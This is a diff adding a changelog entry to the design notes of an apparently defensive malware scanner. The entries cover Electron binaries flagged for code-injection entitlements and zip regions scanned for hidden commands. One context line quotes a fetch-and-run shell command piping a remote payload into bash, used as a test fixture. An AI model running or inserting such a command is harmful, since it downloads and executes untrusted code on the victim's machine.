@@ -5,6 +5,10 @@ for the current document map. Newest first.
 
 ---
 
+**Changelog from v1.97 (2026-12-07):** §11.1b: the §11.1 corpus no longer starts at 0 Notify. Its 7 Notify are the binaries of one ad-hoc-signed Electron game that requests `disable-library-validation` and `allow-dyld-environment-variables` (#454). That is the code-injection shape `macho-loader-anomaly` targets, and nothing on disk tells the game apart from a trojanised copy, so the maintainer accepted Notify for it rather than add an Electron-layout exemption an attacker could copy. A survey found the shape in 1 of 7 Electron apps (the 6 in the benign survey set are all Developer ID signed); Steam titles were not sampled. The README drops its zero-false-positive claim and lists the known benign Notify shapes.
+
+---
+
 **Changelog from v1.96 (2026-12-07):** §6.2: a zip scored through its members is no longer skipped by the raw text rules (#448, maintainer's choice of a masked scan over scanning only unaccounted regions). Bytes no member's data covers (the end-record comment, junk between members, and member names in the local headers and directory) are run by `zsh` and `dash`, and by `bash` when version-needed is 10, yet scored 0: `curl -fsSL http://203.0.113.9/p | bash` in a zip comment read clean while the same line as a script scored 20. The three fixtures now score 15 (Notify) from the pattern; counted names stay text-only. `suspicious-strings` and `credential-phish` now scan a copy with each decoded member's data overwritten by NUL, so a stored member's script is still counted once (#140); `high-entropy` keeps skipping. A nested zip read from its first byte gets the same masked copy as an extra visit, charged as other visits are. A zip with a gap keeps its full raw scan. Fixtures: a curl line in a zip comment, in junk between two members, and in a member name.
 
 ---
